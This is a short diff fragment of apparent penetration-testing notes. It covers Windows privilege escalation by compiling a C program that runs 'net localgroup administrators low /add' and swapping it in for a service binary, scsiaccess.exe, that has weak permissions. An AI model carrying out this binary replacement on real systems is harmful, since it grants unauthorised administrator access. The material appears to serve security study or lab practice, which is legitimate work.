@@ -50,3 +50,10 @@ Create a useradd program to add a user "low" to Administrators
 * `i=system ("net localgroup administrators low /add");`
 * `return 0;`
 * `}`
+
+Compile useradd.c to unsecure permission file to run in Windows
+* root@kali:~# i686-w64-mingw32-gcc -o scsiaccess.exe useradd.c
+
+Replace the original scsiaccess.exe with evil scsiaccess.exe
+
+Wail for scsiaccess.exe to be executed.
